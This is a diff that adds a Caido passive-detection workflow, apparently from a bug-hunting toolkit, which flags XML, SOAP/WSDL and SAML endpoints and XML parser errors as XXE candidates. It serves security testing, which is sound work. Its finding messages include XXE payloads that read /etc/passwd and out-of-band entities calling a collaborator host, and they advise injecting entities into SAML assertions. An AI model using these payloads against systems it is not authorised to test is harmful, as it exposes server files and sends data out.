@@ -1,0 +1,185 @@
+{
+  "description": "Detects XML input surfaces, SOAP/WSDL endpoints, SAML flows, and XML parser errors indicating XXE attack surface",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 3
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "false",
+          "node_id": 3
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 4
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "true",
+          "node_id": 3
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 5
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "true",
+          "node_id": 5
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 4
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "false",
+          "node_id": 5
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "passive_end",
+        "definition_id": "caido/passive-end",
+        "display": {
+          "x": 0,
+          "y": 285
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Passive End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "on_intercept_response",
+        "definition_id": "caido/on-intercept-response",
+        "display": {
+          "x": 0,
+          "y": 10
+        },
+        "id": 2,
+        "inputs": [],
+        "name": "On Intercept Response",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "in_scope",
+        "definition_id": "caido/in-scope",
+        "display": {
+          "x": 0,
+          "y": 85
+        },
+        "id": 3,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          }
+        ],
+        "name": "In Scope",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 0,
+          "y": 205
+        },
+        "id": 4,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$on_intercept_response.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * OpenHunt Detection: XXE / XML Processing Surface\n * ID: hunt-xxe-xml-processing-surface\n * Category: Injection\n * Colour: #f59e0b\n * Dedup: per-host-path\n * Skill refs: ~/.claude/skills/xxe-injection/\n * Community overlap: detect-viewstate covers __VIEWSTATE; we complement with broader XML/SOAP/SVG\n *   input surface, WSDL endpoints, SAML flows, and XML parser error patterns in responses.\n */\n/**\n * Case-insensitive header lookup helper.\n * Caido SDK getHeaders() returns original-case keys (e.g. Content-Type, X-Powered-By).\n * This helper normalises them to lowercase for consistent access.\n */\nfunction lowerHeaders(hdrs) {\n  const out = {};\n  const keys = Object.keys(hdrs);\n  for (let i = 0; i < keys.length; i++) {\n    out[keys[i].toLowerCase()] = hdrs[keys[i]];\n  }\n  return out;\n}\n\nexport async function run({ request, response }, sdk) {\n  if (!response) return;\n\n  const host = request.getHost();\n  const path = request.getPath();\n  const method = request.getMethod();\n  const query = request.getQuery() ?? '';\n  const reqHeaders = lowerHeaders(request.getHeaders());\n  const reqContentType = (reqHeaders['content-type']?.[0] ?? '').toLowerCase();\n  const reqBody = request.getBody()?.toText() ?? '';\n  const code = response.getCode();\n  const respHeaders = lowerHeaders(response.getHeaders());\n  const respContentType = (respHeaders['content-type']?.[0] ?? '').toLowerCase();\n  const respBody = response.getBody()?.toText() ?? '';\n\n  if ((response.getBody()?.length ?? 0) > 500000) return;\n\n  const findings = [];\n\n  // --- Detection A: XML content in request (input surface) ---\n  const xmlContentTypes = [\n    'application/xml',\n    'text/xml',\n    'application/soap+xml',\n    'application/xhtml+xml',\n    'image/svg+xml',\n  ];\n  const isXmlContentType = xmlContentTypes.some(ct => reqContentType.includes(ct));\n\n  const xmlBodyPatterns = [\n    /^<\\?xml[\\s>]/i,\n    /<!DOCTYPE\\s/i,\n    /<!ENTITY\\s/i,\n    /<soap:/i,\n    /<soapenv:/i,\n  ];\n  const hasXmlBody = xmlBodyPatterns.some(re => re.test(reqBody.trimStart()));\n\n  // Multipart upload with XML-related filename\n  const xmlUploadRe = /filename\\s*=\\s*[\"'][^\"']*\\.(xml|svg|xsl|xslt|dtd|wsdl)[\"']/i;\n  const isXmlUpload = reqContentType.includes('multipart') && xmlUploadRe.test(reqBody);\n\n  if (isXmlContentType || hasXmlBody || isXmlUpload) {\n    let detail = 'Request sends XML-typed content';\n    if (isXmlContentType) detail += `\\nContent-Type: ${reqContentType}`;\n    if (hasXmlBody) detail += '\\nRequest body contains XML declaration, DOCTYPE, ENTITY, or SOAP envelope';\n    if (isXmlUpload) detail += '\\nMultipart upload includes XML-related file extension';\n    detail += '\\nTest for XXE via external entity injection:\\n  <!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\\n  <!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://burpcollaborator.net/\">]>';\n\n    findings.push({\n      title: 'DETECT: XML Input Surface (XXE Candidate)',\n      detail,\n      confidence: isXmlContentType || hasXmlBody ? 'High' : 'Medium',\n      slug: 'XmlInputSurface',\n    });\n  }\n\n  // --- Detection B: SOAP / WSDL endpoint surface ---\n  const fullPath = path + (query ? '?' + query : '');\n  const soapWsdlPaths = [\n    /[?&]wsdl(?:=|$)/i,\n    /\\/wsdl(?:\\/|$)/i,\n    /\\/soap(?:\\/|$)/i,\n    /\\/ws\\//i,\n    /\\/services\\//i,\n    /\\/xmlrpc(?:\\.php)?(?:\\/|$)/i,\n  ];\n  const isSoapWsdlPath = soapWsdlPaths.some(re => re.test(fullPath));\n\n  if (isSoapWsdlPath) {\n    findings.push({\n      title: 'DETECT: SOAP / WSDL Endpoint Surface',\n      detail: `Path matches SOAP/WSDL/XMLRPC endpoint pattern: ${path}\\nEndpoints: WSDL services expose full operation surface for SOAP injection\\nTest for XXE in SOAP body, WS-Security header injection, parameter tampering`,\n      confidence: 'Medium',\n      slug: 'SoapWsdlEndpoint',\n    });\n  }\n\n  // SOAP response confirmation (upgrade confidence)\n  const soapRespPatterns = [/<methodResponse>/i, /<fault>/i, /<soap:Fault>/i, /<faultstring>/i];\n  if (soapRespPatterns.some(re => re.test(respBody))) {\n    findings.push({\n      title: 'DETECT: SOAP / XMLRPC Response Confirmed',\n      detail: `Response contains SOAP/XMLRPC envelope elements (methodResponse, fault, soap:Fault, faultstring)\\nPath: ${path}\\nConfirmed XML processing — test XXE via SOAP body entity injection`,\n      confidence: 'High',\n      slug: 'SoapRespConfirmed',\n    });\n  }\n\n  // --- Detection C: SAML surface ---\n  const samlPathRe = /\\/saml(?:\\/|$)|\\/sso(?:\\/|$)/i;\n  const samlBodyRe = /SAMLResponse|SAMLRequest|<samlp:|<saml:/i;\n  const isSamlPath = samlPathRe.test(path);\n  const isSamlBody = samlBodyRe.test(reqBody) || samlBodyRe.test(respBody);\n\n  if (isSamlPath || isSamlBody) {\n    const sources = [];\n    if (isSamlPath) sources.push('SAML path pattern');\n    if (isSamlBody) sources.push('SAMLResponse/SAMLRequest in body');\n    findings.push({\n      title: 'DETECT: SAML XML Processing Surface',\n      detail: `SAML surface detected via: ${sources.join(', ')}\\nSAML assertions are base64-encoded XML — decode and inject XXE entity into AuthnRequest or Response\\nTest with <!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]> before root element`,\n      confidence: 'Medium',\n      slug: 'SamlXmlSurface',\n    });\n  }\n\n  // --- Detection D: XML parser errors in response ---\n  const xmlParserErrors = [\n    { re: /SAXParseException|XMLReader|XMLParser|DOMParser|SimpleXML/i, name: 'XML parser class name' },\n    { re: /DOCTYPE is disallowed when the feature/i, name: 'DOCTYPE feature disabled message' },\n    { re: /FEATURE_SECURE_PROCESSING/i, name: 'FEATURE_SECURE_PROCESSING reference' },\n    { re: /entity\\s+(?:reference\\s+)?not allowed/i, name: 'entity not allowed error' },\n    { re: /XML\\s+parser\\s+error/i, name: 'generic XML parser error' },\n    { re: /Failed to parse XML/i, name: 'Failed to parse XML' },\n    { re: /com\\.sun\\.xml\\.|org\\.xml\\.sax\\.|javax\\.xml\\./i, name: 'Java XML parser stack trace' },\n    { re: /<?xml[^>]*?>\\s*<!DOCTYPE[^>]*?SYSTEM/i, name: 'DOCTYPE SYSTEM reflected in error' },\n    { re: /Premature end of file|Content is not allowed in prolog/i, name: 'XML structure error' },\n  ];\n\n  for (const { re, name } of xmlParserErrors) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: `DETECT: XML Parser Error in Response (${name})`,\n        detail: `Response reveals XML parser internals: ${name}\\nThis confirms server-side XML parsing — blind XXE may succeed even without error-based extraction\\nTest with OOB exfiltration: <!ENTITY xxe SYSTEM \"http://collaborator/\">`,\n        confidence: 'High',\n        slug: 'XmlParserError',\n      });\n      break; // One parser-error finding per response\n    }\n  }\n\n  // --- Create findings ---\n  for (const f of findings) {\n    const dedupeKey = `detect:hunt-xxe-xml-surface:${host}:${path}:${f.slug}`;\n\n    await sdk.findings.create({\n      title: f.title,\n      description: `Host: ${host}\\nPath: ${path}\\nMethod: ${method}\\nConfidence: ${f.confidence}\\n${f.detail}\\nSkill: ~/.claude/skills/xxe-injection/`,\n      reporter: 'openhunt-detect',\n      request,\n      dedupeKey: dedupeKey,\n    });\n  }\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "XXE / XML Processing Surface",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "matches_httpql",
+        "definition_id": "caido/httpql-matches",
+        "version": "0.2.0",
+        "name": "Matches HTTPQL",
+        "id": 5,
+        "display": {
+          "x": 0,
+          "y": 125
+        },
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$on_intercept_response.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "query",
+            "value": {
+              "data": "req.raw.regex:\"(?i)content-type: (application|text)/xml\" OR req.raw.regex:\"(?i)content-type: (application/soap|image/svg)\" OR req.raw.cont:\"<?xml\" OR req.path.regex:\"(?i)(\\\\.xml|\\\\.wsdl|/ws/|/soap|/xmlrpc)\"",
+              "kind": "string"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  "id": "d4e5f6a7-b8c9-4d0e-8f2a-3b4c5d6e7f8a",
+  "kind": "passive",
+  "name": "XXE / XML Processing Surface"
+}
